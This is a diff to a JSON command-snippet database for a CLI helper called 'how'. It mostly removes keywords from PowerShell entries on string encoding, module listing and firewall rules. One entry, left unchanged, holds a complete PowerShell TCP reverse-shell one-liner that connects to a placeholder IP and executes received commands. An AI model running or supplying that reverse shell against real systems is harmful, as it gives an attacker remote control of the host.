-      "text",
-      "powershell"
+      "text"
     ]
   },
   {
@@ -2834,11 +1938,8 @@
     "description": "URL encode a string with PowerShell",
     "command": "[uri]::EscapeDataString('{{pattern}}')",
     "keywords": [
-      "encode",
       "escape",
-      "string",
-      "text",
-      "powershell"
+      "text"
     ]
   },
   {
@@ -2846,11 +1947,8 @@
     "description": "URL decode a string with PowerShell",
     "command": "[uri]::UnescapeDataString('{{pattern}}')",
     "keywords": [
-      "decode",
       "unescape",
-      "string",
-      "text",
-      "powershell"
+      "text"
     ]
   },
   {
@@ -2858,11 +1956,8 @@
     "description": "HTML encode a string with PowerShell",
     "command": "[Net.WebUtility]::HtmlEncode('{{pattern}}')",
     "keywords": [
-      "encode",
       "escape",
-      "string",
-      "text",
-      "powershell"
+      "text"
     ]
   },
   {
@@ -2870,11 +1965,8 @@
     "description": "HTML decode a string with PowerShell",
     "command": "[Net.WebUtility]::HtmlDecode('{{pattern}}')",
     "keywords": [
-      "decode",
       "unescape",
-      "string",
-      "text",
-      "powershell"
+      "text"
     ]
   },
   {
@@ -2882,13 +1974,9 @@
     "description": "Install the how shell widget in PowerShell",
     "command": "how init powershell | Out-String | Invoke-Expression",
     "keywords": [
-      "install",
-      "shell",
-      "widget",
       "hook",
       "integration",
       "init",
-      "powershell",
       "ctrl-g"
     ]
   },
@@ -2897,14 +1985,9 @@
     "description": "Install the how shell widget with fzf picking in PowerShell",
     "command": "how init powershell --pick | Out-String | Invoke-Expression",
     "keywords": [
-      "install",
-      "shell",
-      "widget",
       "hook",
       "integration",
       "init",
-      "fzf",
-      "powershell",
       "ctrl-g"
     ]
   },
@@ -2913,72 +1996,41 @@
     "description": "Install how completions in PowerShell",
     "command": "how completions powershell | Out-String | Invoke-Expression",
     "keywords": [
-      "install",
-      "completions",
-      "completion",
-      "powershell"
+      "completion"
     ]
   },
   {
     "title": "pwsh",
     "description": "Set the execution policy for the current PowerShell session.",
     "command": "pwsh -ExecutionPolicy {{policy}}",
-    "keywords": [
-      "set",
-      "powershell",
-      "execution",
-      "policy",
-      "session"
-    ]
+    "keywords": []
   },
   {
     "title": "PowerShell",
     "description": "Show the short inline help for a command in PowerShell.",
     "command": "{{command}} -?",
-    "keywords": [
-      "show",
-      "short",
-      "help",
-      "inline",
-      "command"
-    ]
+    "keywords": []
   },
   {
     "title": "Select-Object",
     "description": "Show every property of a PowerShell object rather than the default table view.",
     "command": "{{command}} | Select-Object *",
     "keywords": [
-      "show",
-      "every",
-      "property",
-      "object",
       "wildcard",
-      "select",
-      "powershell"
+      "select"
     ]
   },
   {
     "title": "Get-Module",
     "description": "List the modules that are loaded in the current PowerShell session.",
     "command": "Get-Module",
-    "keywords": [
-      "list",
-      "loaded",
-      "modules",
-      "current",
-      "session",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Get-Module",
     "description": "Show the loaded module that has the given name.",
     "command": "Get-Module {{name}}",
     "keywords": [
-      "show",
-      "loaded",
-      "module",
-      "name",
       "powershell"
     ]
   },
@@ -2987,10 +2039,6 @@
     "description": "Show every property of one module, including properties the default view hides.",
     "command": "Get-Module {{name}} | Format-List *",
     "keywords": [
-      "show",
-      "every",
-      "property",
-      "module",
       "hidden",
       "format",
       "list",
@@ -3001,28 +2049,17 @@
     "title": "Get-NetFirewallRule",
     "description": "With PowerShell, find a firewall rule by its display name.",
     "command": "Get-NetFirewallRule -DisplayName '{{name}}'",
-    "keywords": [
-      "find",
-      "firewall",
-      "rule",
-      "display",
-      "name",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Get-NetFirewallRule",
     "description": "Use PowerShell to filter firewall rules by their direction and action.",
     "command": "Get-NetFirewallRule -Direction {{Inbound|Outbound}} -Action {{Allow|Block}}",
     "keywords": [
-      "filter",
-      "firewall",
-      "rules",
       "inbound",
       "outbound",
       "allow",
-      "block",
-      "powershell"
+      "block"
     ]
   },
   {
@@ -3030,12 +2067,7 @@
     "description": "With PowerShell, enable or disable a firewall rule that already exists.",
     "command": "Set-NetFirewallRule -Name '{{name}}' -Enabled {{True|False}}",
     "keywords": [
-      "enable",
-      "disable",
-      "existing",
-      "firewall",
-      "rule",
-      "powershell"
+      "existing"
     ]
   },
   {
@@ -3043,10 +2075,6 @@
     "description": "Start a PowerShell TCP reverse shell without loading the user profile",
     "command": "powershell -nop -c \"$client = New-Object System.Net.Sockets.TCPClient('{{local_ip}}',{{port}});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()\"",
     "keywords": [
-      "reverse",
-      "shell",
-      "tcp",
-      "profile",
       "sockets",
       "client"
     ]
